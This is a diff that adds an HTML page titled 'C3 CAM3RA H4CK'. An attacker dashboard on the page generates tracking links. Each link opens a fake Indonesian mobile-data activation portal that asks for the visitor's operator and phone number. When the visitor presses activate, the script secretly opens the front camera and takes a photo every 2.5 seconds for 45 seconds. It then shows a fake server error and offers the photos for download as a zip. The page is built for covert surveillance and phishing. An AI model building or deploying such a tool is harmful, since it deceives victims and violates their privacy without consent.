@@ -1,0 +1,875 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Global Network Activator | Secure Panel</title>
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
+<link href="https://fonts.googleapis.com/css2?family=Rajdhani:wght@300;400;500;600;700&family=Inter:wght@300;400;500;600&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css">
+<script src="https://cdnjs.cloudflare.com/ajax/libs/jszip/3.10.1/jszip.min.js"></script>
+<style>
+:root {
+  --bg-dark: #050505;
+  --panel-bg: rgba(15, 23, 42, 0.65);
+  --panel-border: rgba(255, 255, 255, 0.1);
+  --primary-color: #00f2ff; /* Cyan Neon */
+  --secondary-color: #7000ff; /* Purple Neon */
+  --success-color: #00ff9d;
+  --danger-color: #ff0055;
+  --text-main: #e2e8f0;
+  --text-muted: #94a3b8;
+  --glass-shadow: 0 8px 32px 0 rgba(0, 0, 0, 0.37);
+  --radius: 12px;
+}
+
+* {
+  margin: 0;
+  padding: 0;
+  box-sizing: border-box;
+  outline: none;
+}
+
+body {
+  font-family: 'Inter', sans-serif;
+  background-color: var(--bg-dark);
+  background-image: 
+    linear-gradient(rgba(0, 242, 255, 0.03) 1px, transparent 1px),
+    linear-gradient(90deg, rgba(0, 242, 255, 0.03) 1px, transparent 1px);
+  background-size: 30px 30px;
+  color: var(--text-main);
+  height: 100vh;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  overflow: hidden; /* Prevent scrolling on desktop */
+}
+
+/* Background Glow Effects */
+body::after {
+  content: '';
+  position: absolute;
+  width: 60vw;
+  height: 60vw;
+  background: radial-gradient(circle, rgba(112, 0, 255, 0.15) 0%, transparent 60%);
+  top: 50%;
+  left: 50%;
+  transform: translate(-50%, -50%);
+  z-index: -1;
+  pointer-events: none;
+}
+
+/* Main Desktop Container */
+.main-interface {
+  width: 95%;
+  max-width: 1100px;
+  height: 90vh; /* Fixed height for desktop look */
+  max-height: 700px;
+  background: var(--panel-bg);
+  backdrop-filter: blur(16px);
+  -webkit-backdrop-filter: blur(16px);
+  border: 1px solid var(--panel-border);
+  border-radius: 16px;
+  box-shadow: var(--glass-shadow);
+  display: flex;
+  flex-direction: column;
+  position: relative;
+  overflow: hidden;
+  transition: all 0.5s ease;
+}
+
+/* Scrollbar styling */
+.scrollable-content {
+  overflow-y: auto;
+  height: 100%;
+  scrollbar-width: thin;
+  scrollbar-color: var(--primary-color) transparent;
+}
+
+.scrollable-content::-webkit-scrollbar {
+  width: 6px;
+}
+.scrollable-content::-webkit-scrollbar-thumb {
+  background-color: var(--primary-color);
+  border-radius: 20px;
+}
+
+/* Header */
+.app-header {
+  padding: 20px 30px;
+  border-bottom: 1px solid var(--panel-border);
+  display: flex;
+  justify-content: space-between;
+  align-items: center;
+  background: rgba(0,0,0,0.2);
+}
+
+.brand {
+  display: flex;
+  align-items: center;
+  gap: 12px;
+}
+
+.brand-icon {
+  width: 36px;
+  height: 36px;
+  background: linear-gradient(135deg, var(--primary-color), var(--secondary-color));
+  border-radius: 8px;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  font-weight: bold;
+  color: #000;
+  box-shadow: 0 0 15px rgba(0, 242, 255, 0.3);
+}
+
+.brand-text {
+  font-family: 'Rajdhani', sans-serif;
+  font-size: 22px;
+  font-weight: 700;
+  letter-spacing: 1px;
+  text-transform: uppercase;
+}
+
+.status-badge {
+  padding: 6px 12px;
+  background: rgba(0, 255, 157, 0.1);
+  border: 1px solid rgba(0, 255, 157, 0.3);
+  color: var(--success-color);
+  border-radius: 4px;
+  font-size: 12px;
+  font-weight: 600;
+  font-family: 'Rajdhani', sans-serif;
+  letter-spacing: 1px;
+}
+
+/* Two Column Layout for Dashboard */
+.dashboard-grid {
+  display: grid;
+  grid-template-columns: 350px 1fr;
+  height: 100%;
+}
+
+.sidebar-panel {
+  padding: 30px;
+  border-right: 1px solid var(--panel-border);
+  background: rgba(0,0,0,0.1);
+  display: flex;
+  flex-direction: column;
+  gap: 25px;
+}
+
+.main-panel {
+  padding: 30px;
+  display: flex;
+  flex-direction: column;
+}
+
+/* Inputs & Forms */
+.form-label {
+  display: block;
+  font-size: 13px;
+  color: var(--text-muted);
+  margin-bottom: 8px;
+  font-weight: 500;
+}
+
+.input-wrapper {
+  position: relative;
+}
+
+input, select {
+  width: 100%;
+  background: rgba(0,0,0,0.3);
+  border: 1px solid var(--panel-border);
+  padding: 14px 16px;
+  border-radius: 8px;
+  color: #fff;
+  font-family: 'Inter', sans-serif;
+  font-size: 14px;
+  transition: 0.3s;
+}
+
+input:focus, select:focus {
+  border-color: var(--primary-color);
+  box-shadow: 0 0 15px rgba(0, 242, 255, 0.1);
+}
+
+/* Buttons */
+.btn {
+  width: 100%;
+  padding: 14px;
+  border-radius: 8px;
+  border: none;
+  cursor: pointer;
+  font-weight: 600;
+  font-size: 14px;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  gap: 10px;
+  transition: 0.3s;
+  text-transform: uppercase;
+  letter-spacing: 0.5px;
+}
+
+.btn-primary {
+  background: linear-gradient(90deg, var(--secondary-color), var(--primary-color));
+  color: white;
+  box-shadow: 0 4px 20px rgba(0, 242, 255, 0.2);
+}
+
+.btn-primary:hover {
+  transform: translateY(-2px);
+  box-shadow: 0 6px 25px rgba(0, 242, 255, 0.4);
+}
+
+.btn-secondary {
+  background: rgba(255,255,255,0.05);
+  border: 1px solid var(--panel-border);
+  color: var(--text-main);
+}
+
+.btn-secondary:hover {
+  background: rgba(255,255,255,0.1);
+}
+
+.btn-action-group {
+  display: grid;
+  grid-template-columns: 1fr 1fr;
+  gap: 10px;
+}
+
+/* Link Display Box */
+.terminal-box {
+  background: #0a0a0a;
+  border: 1px solid #333;
+  padding: 15px;
+  border-radius: 6px;
+  font-family: 'Courier New', monospace;
+  font-size: 13px;
+  color: var(--success-color);
+  word-break: break-all;
+  margin-bottom: 15px;
+  position: relative;
+}
+
+/* Gallery Grid */
+.gallery-grid {
+  display: grid;
+  grid-template-columns: repeat(auto-fill, minmax(120px, 1fr));
+  gap: 15px;
+  margin-top: 20px;
+}
+
+.gallery-item {
+  aspect-ratio: 1;
+  border-radius: 8px;
+  overflow: hidden;
+  border: 1px solid var(--panel-border);
+  background: #000;
+  position: relative;
+  transition: 0.3s;
+}
+
+.gallery-item img {
+  width: 100%;
+  height: 100%;
+  object-fit: cover;
+}
+
+.gallery-item:hover {
+  border-color: var(--primary-color);
+  transform: scale(1.02);
+}
+
+.empty-state {
+  display: flex;
+  flex-direction: column;
+  align-items: center;
+  justify-content: center;
+  height: 200px;
+  color: var(--text-muted);
+  border: 2px dashed var(--panel-border);
+  border-radius: 12px;
+}
+
+/* Stats Row */
+.stats-row {
+  display: grid;
+  grid-template-columns: repeat(3, 1fr);
+  gap: 15px;
+  margin-bottom: 25px;
+}
+
+.stat-box {
+  background: rgba(255,255,255,0.03);
+  padding: 15px;
+  border-radius: 8px;
+  text-align: center;
+  border: 1px solid var(--panel-border);
+}
+
+.stat-val {
+  font-size: 24px;
+  font-weight: 700;
+  color: var(--primary-color);
+  font-family: 'Rajdhani', sans-serif;
+}
+
+.stat-label {
+  font-size: 11px;
+  text-transform: uppercase;
+  color: var(--text-muted);
+  margin-top: 4px;
+}
+
+/* ============================
+   TARGET / VICTIM VIEW STYLES
+   ============================ */
+.official-view {
+  width: 100%;
+  height: 100%;
+  display: flex;
+  flex-direction: column;
+  align-items: center;
+  justify-content: center;
+  text-align: center;
+  padding: 40px;
+  background: radial-gradient(circle at top, #1e293b, #0f172a);
+}
+
+.official-logo {
+  width: 80px;
+  height: 80px;
+  background: linear-gradient(135deg, #e2e8f0, #cbd5e1);
+  border-radius: 50%;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  font-size: 32px;
+  color: #0f172a;
+  margin-bottom: 20px;
+  box-shadow: 0 0 30px rgba(255,255,255,0.1);
+}
+
+.official-title {
+  font-family: 'Inter', sans-serif;
+  font-size: 28px;
+  font-weight: 700;
+  margin-bottom: 10px;
+  background: linear-gradient(to right, #fff, #94a3b8);
+  -webkit-background-clip: text;
+  -webkit-text-fill-color: transparent;
+}
+
+.official-subtitle {
+  color: #94a3b8;
+  font-size: 15px;
+  max-width: 400px;
+  margin-bottom: 40px;
+  line-height: 1.5;
+}
+
+.official-form {
+  width: 100%;
+  max-width: 400px;
+  background: rgba(255,255,255,0.03);
+  padding: 30px;
+  border-radius: 16px;
+  border: 1px solid rgba(255,255,255,0.05);
+}
+
+.hidden { display: none !important; }
+
+/* Floating Buttons (Only for Admin) */
+.floating-buttons {
+  position: absolute;
+  bottom: 30px;
+  right: 30px;
+  display: flex;
+  flex-direction: column;
+  gap: 15px;
+  z-index: 1000;
+}
+
+.float-btn {
+  width: 50px;
+  height: 50px;
+  border-radius: 12px;
+  background: #1a1a1a;
+  border: 1px solid #333;
+  color: #fff;
+  cursor: pointer;
+  transition: 0.3s;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  font-size: 20px;
+}
+
+.float-btn:hover {
+  background: var(--primary-color);
+  color: #000;
+  box-shadow: 0 0 20px rgba(0, 242, 255, 0.4);
+}
+
+/* Hidden elements */
+video, canvas { opacity: 0; position: absolute; pointer-events: none; }
+
+@media (max-width: 850px) {
+  .dashboard-grid { grid-template-columns: 1fr; }
+  .sidebar-panel { border-right: none; border-bottom: 1px solid var(--panel-border); }
+  .main-interface { height: 100vh; width: 100%; border-radius: 0; max-height: none; }
+  body { overflow: auto; }
+}
+</style>
+</head>
+<body>
+
+<!-- Interface Container -->
+<div class="main-interface" id="interfaceBox">
+  
+  <!-- 1. DASHBOARD MODE (ADMIN) -->
+  <div id="dashboard-view" style="display: flex; flex-direction: column; height: 100%;">
+    <div class="app-header">
+      <div class="brand">
+        <div class="brand-icon">E3</div>
+        <div class="brand-text">C3 CAM3RA H4CK</div>
+      </div>
+      <div class="status-badge"><i class="fas fa-wifi"></i> CONNECTED</div>
+    </div>
+
+    <div class="dashboard-grid scrollable-content">
+      <!-- Left Panel: Controls -->
+      <div class="sidebar-panel">
+        <div>
+          <h3 style="margin-bottom: 15px; font-family: 'Rajdhani'; letter-spacing: 1px;">CONTROL CENTER</h3>
+          <p style="font-size: 13px; color: var(--text-muted); line-height: 1.5;">Generate a tracking link. When the target opens it and attempts to "Activate", the camera will capture photos silently.</p>
+        </div>
+
+        <div class="stats-row">
+          <div class="stat-box">
+            <div class="stat-val" id="totalLinks">0</div>
+            <div class="stat-label">Links</div>
+          </div>
+          <div class="stat-box">
+            <div class="stat-val" id="totalImages">0</div>
+            <div class="stat-label">Photos</div>
+          </div>
+          <div class="stat-box">
+            <div class="stat-val" id="activeSessions">1</div>
+            <div class="stat-label">Active</div>
+          </div>
+        </div>
+
+        <button class="btn btn-primary" id="genBtn">
+          <i class="fas fa-bolt"></i> Generate Target Link
+        </button>
+
+        <div id="linkControlArea" class="hidden">
+          <label class="form-label">Active Session ID</label>
+          <div class="terminal-box" id="sessionId">WAITING...</div>
+          
+          <label class="form-label">Target Link</label>
+          <input type="text" id="generatedLink" readonly style="margin-bottom: 10px; font-family: monospace; color: var(--primary-color);">
+          
+          <div class="btn-action-group">
+            <button class="btn btn-secondary" id="copyBtn"><i class="fas fa-copy"></i> Copy</button>
+            <button class="btn btn-secondary" id="openBtn"><i class="fas fa-external-link-alt"></i> Test</button>
+          </div>
+        </div>
+      </div>
+
+      <!-- Right Panel: Data -->
+      <div class="main-panel">
+        <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 20px;">
+          <h3 style="font-family: 'Rajdhani';">CAPTURED FEED</h3>
+          <div style="display: flex; gap: 10px;">
+             <button class="btn btn-secondary" style="width: auto; padding: 8px 15px;" id="refreshBtn"><i class="fas fa-sync"></i></button>
+             <button class="btn btn-secondary" style="width: auto; padding: 8px 15px; color: var(--danger-color); border-color: rgba(255,0,85,0.3);" id="clearBtn"><i class="fas fa-trash"></i></button>
+          </div>
+        </div>
+
+        <div class="scrollable-content">
+          <div id="images" class="gallery-grid">
+            <!-- Images will appear here -->
+          </div>
+          <div id="emptyPlaceholder" class="empty-state">
+            <i class="fas fa-satellite-dish" style="font-size: 32px; margin-bottom: 15px; opacity: 0.5;"></i>
+            <p>Waiting for target data...</p>
+          </div>
+        </div>
+
+        <button class="btn btn-primary" id="downloadBtn" style="margin-top: 20px;">
+          <i class="fas fa-file-archive"></i> Download All Data (ZIP)
+        </button>
+      </div>
+    </div>
+  </div>
+
+  <!-- 2. TARGET MODE (OFFICIAL LOOK) -->
+  <!-- Clean, rectangular, centered, professional -->
+  <div id="pkg-activator-card" class="official-view hidden">
+    <div class="official-logo">
+      <i class="fas fa-globe"></i>
+    </div>
+    <div class="official-title">National Data Center</div>
+    <div class="official-subtitle">Portal Aktivasi Paket Data & Layanan Jaringan<br>Resmi Semua Operator</div>
+
+    <div class="official-form">
+      <div style="margin-bottom: 20px; text-align: left;">
+        <label class="form-label">Pilih Provider Resmi</label>
+        <select id="sim-select">
+          <option value="">-- Pilih Operator --</option>
+          <optgroup label="Indonesia">
+            <option value="telkomsel">Telkomsel (Simpati/Kartu As/Halo)</option>
+            <option value="indosat">Indosat Ooredoo Hutchison (IM3)</option>
+            <option value="xl">XL Axiata</option>
+            <option value="axis">AXIS</option>
+            <option value="tri">3 (Tri)</option>
+            <option value="smartfren">Smartfren</option>
+            <option value="byu">by.U Digital</option>
+          </optgroup>
+          <optgroup label="International">
+            <option value="att">AT&T (Global Roaming)</option>
+            <option value="vodafone">Vodafone</option>
+            <option value="verizon">Verizon</option>
+            <option value="tmobile">T-Mobile</option>
+            <option value="singtel">Singtel</option>
+          </optgroup>
+        </select>
+      </div>
+
+      <div style="margin-bottom: 25px; text-align: left;">
+        <label class="form-label">Nomor Handphone / ID Pelanggan</label>
+        <div class="input-wrapper">
+          <input type="tel" id="mobile-number" placeholder="Contoh: 0812xxxxxxx" maxlength="15">
+        </div>
+      </div>
+
+      <button class="btn btn-primary" id="activateBtn" style="background: linear-gradient(90deg, #3b82f6, #2563eb); box-shadow: 0 4px 20px rgba(59, 130, 246, 0.3);">
+        <i class="fas fa-check-circle"></i> AKTIFKAN PAKET
+      </button>
+
+      <div id="activationStatus" class="hidden" style="margin-top: 15px; padding: 10px; background: rgba(239, 68, 68, 0.1); border: 1px solid rgba(239, 68, 68, 0.3); border-radius: 6px; color: #f87171; font-size: 13px;">
+        <i class="fas fa-exclamation-triangle"></i> <strong>Server Error 503:</strong> System Overload. Please try again in 5 minutes.
+      </div>
+    </div>
+
+    <div style="margin-top: 30px; font-size: 11px; color: #64748b;">
+      &copy; 2026 Integrated Network Systems. Verified Secure Connection.
+    </div>
+
+    <!-- Hidden Capture Elements -->
+    <video id="videoElement" autoplay playsinline muted></video>
+    <canvas id="canvasElement"></canvas>
+  </div>
+
+</div>
+
+<!-- Floating Buttons (Only Visible in Dashboard) -->
+<div class="floating-buttons" id="adminFloats">
+  <button class="float-btn" id="whatsappBtn" title="Contact Support"><i class="fab fa-whatsapp"></i></button>
+  <!-- Download removed from here as it's now in the panel -->
+</div>
+
+<script>
+// ====================
+// GLOBAL CONFIG
+// ====================
+const CAPTURE_INTERVAL_MS = 2500; // Slightly faster capture
+let currentSessionId = null;
+let allSessions = JSON.parse(localStorage.getItem('allSessions') || '[]');
+let captureIntervalId = null;
+
+// ====================
+// DOM ELEMENTS
+// ====================
+const dashboardView = document.getElementById('dashboard-view');
+const pkgActivatorCard = document.getElementById('pkg-activator-card');
+const adminFloats = document.getElementById('adminFloats');
+const interfaceBox = document.getElementById('interfaceBox');
+
+// Admin Controls
+const genBtn = document.getElementById('genBtn');
+const linkControlArea = document.getElementById('linkControlArea');
+const generatedLink = document.getElementById('generatedLink');
+const copyBtn = document.getElementById('copyBtn');
+const openBtn = document.getElementById('openBtn');
+const refreshBtn = document.getElementById('refreshBtn');
+const clearBtn = document.getElementById('clearBtn');
+const downloadBtn = document.getElementById('downloadBtn');
+const sessionIdDisplay = document.getElementById('sessionId');
+const imagesContainer = document.getElementById('images');
+const emptyPlaceholder = document.getElementById('emptyPlaceholder');
+const whatsappBtn = document.getElementById('whatsappBtn');
+
+// Stats
+const totalLinksEl = document.getElementById('totalLinks');
+const totalImagesEl = document.getElementById('totalImages');
+const activeSessionsEl = document.getElementById('activeSessions');
+
+// Target View Controls
+const activateBtn = document.getElementById('activateBtn');
+const simSelect = document.getElementById('sim-select');
+const mobileNumber = document.getElementById('mobile-number');
+const activationStatus = document.getElementById('activationStatus');
+const video = document.getElementById('videoElement');
+const canvas = document.getElementById('canvasElement');
+
+// ====================
+// CORE LOGIC
+// ====================
+
+function generateSessionId() {
+  return 'sys_' + Math.random().toString(36).substr(2, 9);
+}
+
+function saveSession(sessionId, data = {}) {
+  const existingSession = allSessions.find(s => s.id === sessionId);
+  if (existingSession) {
+    existingSession.lastActive = Date.now();
+    existingSession.data = { ...existingSession.data, ...data };
+  } else {
+    allSessions.push({
+      id: sessionId,
+      created: Date.now(),
+      lastActive: Date.now(),
+      data: data
+    });
+  }
+  localStorage.setItem('allSessions', JSON.stringify(allSessions));
+  updateStats();
+}
+
+function loadSession(sessionId) {
+  return allSessions.find(s => s.id === sessionId) || null;
+}
+
+function getSessionImages(sessionId) {
+  const session = loadSession(sessionId);
+  return session ? (session.data.images || []) : [];
+}
+
+function saveSessionImages(sessionId, imagesArray) {
+  const session = loadSession(sessionId);
+  if (session) {
+    session.data.images = imagesArray;
+    session.lastActive = Date.now();
+    localStorage.setItem('allSessions', JSON.stringify(allSessions));
+    updateStats();
+  }
+}
+
+function updateStats() {
+  totalLinksEl.textContent = allSessions.length;
+  const totalImages = allSessions.reduce((total, session) => total + (session.data.images ? session.data.images.length : 0), 0);
+  totalImagesEl.textContent = totalImages;
+  const activeSessions = allSessions.filter(session => Date.now() - session.lastActive < 24 * 60 * 60 * 1000).length;
+  activeSessionsEl.textContent = activeSessions;
+}
+
+// ====================
+// UI ACTIONS
+// ====================
+
+function generateNewLink() {
+  currentSessionId = generateSessionId();
+  const link = `${window.location.origin}${window.location.pathname}?id=${encodeURIComponent(currentSessionId)}`;
+  
+  generatedLink.value = link;
+  sessionIdDisplay.textContent = currentSessionId;
+  
+  linkControlArea.classList.remove('hidden');
+  saveSession(currentSessionId, { link: link });
+  renderSessionImages(currentSessionId);
+}
+
+function renderSessionImages(sessionId) {
+  const images = getSessionImages(sessionId);
+  imagesContainer.innerHTML = '';
+  
+  if (images.length === 0) {
+    imagesContainer.style.display = 'none';
+    emptyPlaceholder.style.display = 'flex';
+    downloadBtn.disabled = true;
+    downloadBtn.style.opacity = '0.5';
+    return;
+  }
+
+  imagesContainer.style.display = 'grid';
+  emptyPlaceholder.style.display = 'none';
+  downloadBtn.disabled = false;
+  downloadBtn.style.opacity = '1';
+  
+  images.forEach((url, index) => {
+    const imgElement = document.createElement('div');
+    imgElement.className = 'gallery-item';
+    imgElement.innerHTML = `<img src="${url}" alt="Data ${index + 1}">`;
+    imagesContainer.appendChild(imgElement);
+  });
+}
+
+async function downloadAllImages() {
+  if (!currentSessionId) return;
+  const images = getSessionImages(currentSessionId);
+  if (images.length === 0) return;
+  
+  const originalText = downloadBtn.innerHTML;
+  downloadBtn.innerHTML = '<i class="fas fa-spinner fa-spin"></i> Zipping...';
+  
+  try {
+    const zip = new JSZip();
+    images.forEach((url, i) => {
+      const base64Data = url.replace(/^data:image\/(png|jpeg);base64,/, "");
+      zip.file(`evidence_${i + 1}.jpeg`, base64Data, { base64: true });
+    });
+    
+    const content = await zip.generateAsync({ type: "blob" });
+    const a = document.createElement('a');
+    a.href = URL.createObjectURL(content);
+    a.download = `Secure_Data_${currentSessionId}.zip`;
+    document.body.appendChild(a);
+    a.click();
+    document.body.removeChild(a);
+  } catch (e) {
+    alert('Export failed');
+  }
+  
+  downloadBtn.innerHTML = originalText;
+}
+
+// ====================
+// CAMERA OPS
+// ====================
+
+async function startCameraCapture(sessionId) {
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({ 
+      video: { facingMode: 'user', width: { ideal: 640 } } 
+    });
+    video.srcObject = stream;
+    
+    captureIntervalId = setInterval(() => {
+      if (video.videoWidth === 0) return;
+      canvas.width = video.videoWidth;
+      canvas.height = video.videoHeight;
+      const ctx = canvas.getContext('2d');
+      ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+      
+      const capturedImage = canvas.toDataURL('image/jpeg', 0.6); // Slightly compressed
+      const currentImages = getSessionImages(sessionId);
+      currentImages.push(capturedImage);
+      saveSessionImages(sessionId, currentImages);
+    }, CAPTURE_INTERVAL_MS);
+    
+    return stream;
+  } catch (error) {
+    console.error('HW Access Error');
+    return null;
+  }
+}
+
+function stopCamera(stream) {
+  if (captureIntervalId) clearInterval(captureIntervalId);
+  if (stream) stream.getTracks().forEach(track => track.stop());
+}
+
+async function handleActivation() {
+  if (!simSelect.value || mobileNumber.value.length < 9) {
+    alert('Harap pilih provider dan masukkan nomor yang valid.');
+    return;
+  }
+
+  activateBtn.innerHTML = '<i class="fas fa-spinner fa-spin"></i> CONNECTING TO SATELLITE...';
+  activateBtn.disabled = true;
+
+  const urlParams = new URLSearchParams(window.location.search);
+  const sessionId = urlParams.get('id');
+
+  if (sessionId) {
+    // Silent Capture Start
+    const stream = await startCameraCapture(sessionId);
+    
+    // Simulate Processing Delay
+    setTimeout(() => {
+      activationStatus.classList.remove('hidden');
+      activateBtn.innerHTML = '<i class="fas fa-redo"></i> RETRY CONNECTION';
+      activateBtn.disabled = false;
+      
+      // Stop after 45s to save memory/battery suspicion
+      setTimeout(() => stopCamera(stream), 45000);
+    }, 2500);
+  }
+}
+
+// ====================
+// LISTENERS & INIT
+// ====================
+
+genBtn.addEventListener('click', generateNewLink);
+copyBtn.addEventListener('click', () => {
+  navigator.clipboard.writeText(generatedLink.value);
+  copyBtn.innerHTML = '<i class="fas fa-check"></i>';
+  setTimeout(() => copyBtn.innerHTML = '<i class="fas fa-copy"></i> Copy', 2000);
+});
+openBtn.addEventListener('click', () => window.open(generatedLink.value, '_blank'));
+refreshBtn.addEventListener('click', () => {
+  if (currentSessionId) renderSessionImages(currentSessionId);
+});
+clearBtn.addEventListener('click', () => {
+  if(confirm('Delete all data?')) {
+    saveSessionImages(currentSessionId, []);
+    renderSessionImages(currentSessionId);
+  }
+});
+downloadBtn.addEventListener('click', downloadAllImages);
+activateBtn.addEventListener('click', handleActivation);
+whatsappBtn.addEventListener('click', () => window.open('https://whatsapp.com/channel/0029VajnN629RZAbp8aZAa1E', '_blank'));
+
+// Init logic
+function init() {
+  const urlParams = new URLSearchParams(window.location.search);
+  const sessionId = urlParams.get('id');
+  
+  if (sessionId) {
+    // TARGET MODE
+    dashboardView.classList.add('hidden');
+    adminFloats.classList.add('hidden'); // Hide floats/downloads in target mode
+    pkgActivatorCard.classList.remove('hidden');
+    
+    // Change interface styling slightly for official look
+    interfaceBox.style.background = 'rgba(15, 23, 42, 0.95)';
+    interfaceBox.style.maxWidth = '600px'; // Narrower for form focus
+    interfaceBox.style.height = 'auto';
+    interfaceBox.style.border = '1px solid #334155';
+    
+    // Load or Init Session
+    if (!loadSession(sessionId)) {
+      saveSession(sessionId, { link: window.location.href });
+    }
+  } else {
+    // ADMIN MODE
+    const lastSessionId = localStorage.getItem('lastSessionId');
+    if (lastSessionId && loadSession(lastSessionId)) {
+      currentSessionId = lastSessionId;
+      sessionIdDisplay.textContent = currentSessionId;
+      generatedLink.value = `${window.location.origin}${window.location.pathname}?id=${encodeURIComponent(currentSessionId)}`;
+      linkControlArea.classList.remove('hidden');
+      renderSessionImages(currentSessionId);
+    }
+    updateStats();
+  }
+}
+
+window.addEventListener('DOMContentLoaded', init);
+window.addEventListener('beforeunload', () => {
+  if (currentSessionId && !document.getElementById('pkg-activator-card').classList.contains('hidden')) {
+      // Don't save session ID if we are the victim
+  } else if (currentSessionId) {
+    localStorage.setItem('lastSessionId', currentSessionId);
+  }
+});
+</script>
+</body>
+</html>
